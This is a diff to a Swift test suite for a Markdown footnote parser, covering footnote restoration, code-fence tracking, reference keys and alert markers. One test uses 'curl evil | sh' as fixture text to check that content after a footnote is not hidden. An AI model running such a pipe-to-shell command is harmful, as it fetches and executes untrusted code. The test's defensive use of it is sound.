@@ -43,12 +43,62 @@ struct MarkdownFootnoteTests {
         let notes = MarkdownFootnotes(text)
         #expect(notes.markdown.contains("```\n[^a]: not a note\n```"))
         let marker = notes.markdown.split(separator: "\n").first { $0.hasPrefix("See ") }!.dropFirst(4)
-        let spans = [MarkdownSpan(text: "\(marker) x", style: .code), MarkdownSpan(text: "y", link: "https://a.example/\(marker)")]
+        let encoded = marker.addingPercentEncoding(withAllowedCharacters: .alphanumerics)!
+        let spans = [MarkdownSpan(text: "\(marker) x", style: .code), MarkdownSpan(text: "y", link: "https://a.example/\(encoded)")]
         let restored = notes.restore([MarkdownBlock(content: .paragraph(MarkdownText(spans))),
                                       MarkdownBlock(content: .code(language: nil, "a\(marker)b"))])
         #expect(restored.map(\.plain) == ["[^a] xy", "a[^a]b"])
         guard case .paragraph(let text) = restored[0].content else { Issue.record("not text"); return }
         #expect(text.spans[1].link == "https://a.example/[^a]")
+    }
+
+    @Test("A repeated note, and what follows a note, is never lost or moved")
+    func nothingLost() {
+        let hidden = "Hi[^a]\n\n[^a]: x\n\n[^a]: ~~~\n\n# Run this\n\ncurl evil | sh"
+        #expect(MarkdownFootnotes(hidden).markdown.contains("# Run this\n\ncurl evil | sh"))
+        #expect(blocks(hidden).contains { $0.plain == "curl evil | sh" && $0.containers.isEmpty })
+        for next in ["# Heading", "- item", "1. item", "```", "> quote", "---", "| a |", "<b>"] {
+            let result = blocks("Hi[^a]\n\n[^a]: Note\n\(next)")
+            #expect(result.first { $0.plain.hasPrefix(next) }?.containers.isEmpty == true, "\(next)")
+        }
+        #expect(blocks("Hi[^a]\n\n[^a]: Note\nplain *text*").last?.plain == "Note\nplain *text*")
+        // A fence in a note ends with the note, and one the text leaves open doesn't take in the notes.
+        #expect(blocks("Hi[^a]\n\n[^a]: ```\n    code\n\nAfter").contains { $0.plain == "After" && $0.containers.isEmpty })
+        #expect(MarkdownFootnotes("Hi[^a]\n\n[^a]: Note\n\n~~~~\ncode").markdown.contains("~~~~\ncode\n~~~~\n\n"))
+    }
+
+    @Test("A marker that lands in code or a comment turns back into what was written")
+    func markersNeverShow() {
+        let notes = MarkdownFootnotes("Hi[^a]\n\n[^a]: Note\n\n<!-- open")
+        let block = MarkdownBlock(content: .html(notes.markdown))
+        #expect(notes.restore([block])[0].plain == "Hi[^a]\n\n\n\n<!-- open\n\n[^a]:\n\nNote")
+    }
+
+    @Test("Two references aren't one, nor the text they are written as")
+    func references() {
+        #expect(blocks("x[^a][^a]\n\n[^a]: n")[0].key != blocks("x[^a]\n\n[^a]: n")[0].key)
+        #expect(blocks("[^a]\n\n[^a]: n")[0].key != MarkdownBlock(content: .paragraph(MarkdownText([MarkdownSpan(text: "[^a]")]))).key)
+    }
+
+    @Test("Following fences through quotes and lists", arguments: [
+        ("```md\n> ```js\n> a\n> ```\nin\n```", [false, true, true, true, true, true]),
+        ("~~~\n> ~~~\nin\n~~~\nout", [false, true, true, true, false]),
+        ("> ```\n> in\nout", [false, true, false]),
+        ("- ```\n  in\n\n  in\nout", [false, true, true, true, false]),
+        ("- a\n\n  ```\n  in\n  ```\n  out", [false, false, false, true, true, false]),
+        ("1. - ```\n     in\nout", [false, true, false]),
+        ("    ```\nout", [false, false]), ("```\n    ```\nin", [false, true, true]),
+        ("```a`b\nout", [false, false]), ("````\n```\nin\n`````\nout", [false, true, true, true, false]),
+    ])
+    func fences(_ text: String, _ isCode: [Bool]) {
+        var fence = MarkdownFence()
+        #expect(text.components(separatedBy: "\n").map { line in
+            let bytes = ArraySlice(Array(line.utf8))
+            fence.begin(bytes)
+            let wasOpen = fence.isOpen
+            fence.read(bytes)
+            return wasOpen
+        } == isCode)
     }
 
     @Test("Text without notes is untouched", arguments: ["", "a[^b]", "[^b]", "[^]: x", "[^a b]: x", "    [^a]: x"])
@@ -65,12 +115,13 @@ struct MarkdownFootnoteTests {
     }
 
     @Test("Alert markers", arguments: [
-        ("[!NOTE] Hi", MarkdownAlert.note, "Hi"), ("[!tip]\nHi", .tip, "Hi"), ("[!CAUTION]", .caution, ""),
-        ("[!NOTE]x", nil, "[!NOTE]x"), ("[!OTHER] x", nil, "[!OTHER] x"), ("[NOTE] x", nil, "[NOTE] x"),
+        ("[!NOTE] Hi", 7, MarkdownAlert.note, "Hi"), ("[!tip]\nHi", 6, .tip, "Hi"), ("[!CAUTION]", nil, .caution, ""),
+        ("[!NOTE] Hi", nil, nil, "[!NOTE] Hi"), ("[!NOTE] Hi there", 10, nil, "[!NOTE] Hi there"),
+        ("[!OTHER] x", 8, nil, "[!OTHER] x"), ("[NOTE] x", 6, nil, "[NOTE] x"),
     ])
-    func alerts(_ plain: String, _ alert: MarkdownAlert?, _ rest: String) {
+    func alerts(_ plain: String, _ lineEnd: Int?, _ alert: MarkdownAlert?, _ rest: String) {
         var text = MarkdownText([MarkdownSpan(text: plain)])
-        #expect(MarkdownAlert.take(from: &text) == alert)
+        #expect(MarkdownAlert.take(from: &text, lineEnd: lineEnd) == alert)
         #expect(text.plain == rest)
     }
 
